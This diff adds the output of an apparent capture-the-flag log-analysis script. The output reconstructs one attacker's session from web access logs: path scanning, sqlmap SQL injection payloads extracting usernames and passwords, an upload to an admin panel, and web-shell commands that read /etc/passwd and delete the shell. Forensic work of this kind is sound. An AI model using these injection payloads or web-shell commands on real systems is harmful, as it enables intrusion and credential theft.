@@ -1,0 +1,28 @@
+    requests: 128
+    top client IPs: [('203.0.113.99', 18), ('192.0.2.83', 4), ('192.0.2.60', 4)]
+[*] Everything from 203.0.113.99
+    08:18:54 404 GET  /admin                                                                           Mozilla
+    08:18:56 404 GET  /.git/HEAD                                                                       Mozilla
+    08:19:19 404 GET  /phpmyadmin/                                                                     Mozilla
+    08:19:28 404 GET  /backup.zip                                                                      Mozilla
+    08:19:56 404 GET  /wp-login.php                                                                    Mozilla
+    08:20:06 404 GET  /server-status                                                                   Mozilla
+    08:20:20 500 GET  /products?id=3'                                                                  sqlmap
+    08:20:26 500 GET  /products?id=3 AND 1=1                                                           sqlmap
+    08:20:49 500 GET  /products?id=3 AND 1=2                                                           sqlmap
+    08:20:52 200 GET  /products?id=3 UNION ALL SELECT NULL,NULL,NULL-- -                               sqlmap
+    08:21:13 200 GET  /products?id=3 UNION ALL SELECT username,password,NULL FROM users-- -            sqlmap
+    08:21:26 302 POST /admin/login                                                                     Mozilla
+    08:21:43 200 POST /admin/upload                                                                    Mozilla
+    08:21:44 200 GET  /uploads/img_1337.php?c=id                                                       Mozilla
+    08:22:03 200 GET  /uploads/img_1337.php?c=uname -a                                                 Mozilla
+    08:22:24 200 GET  /uploads/img_1337.php?c=cat /etc/passwd                                          Mozilla
+    08:22:39 200 GET  /uploads/img_1337.php?c=echo RkxBR3t3ZWJzaGVsbHNfbGVhdmVfYWNjZXNzX2xvZ3N9 | base Mozilla
+    08:22:48 200 GET  /uploads/img_1337.php?c=rm -f /var/www/uploads/img_1337.php                      Mozilla
+[*] Commands sent to the web shell (?c=...)
+    id
+    uname -a
+    cat /etc/passwd
+    echo RkxBR3t3ZWJzaGVsbHNfbGVhdmVfYWNjZXNzX2xvZ3N9 | base64 -d > /dev/shm/.note  -> FLAG{webshells_leave_access_logs}
+    rm -f /var/www/uploads/img_1337.php
+[+] FLAG: FLAG{webshells_leave_access_logs}
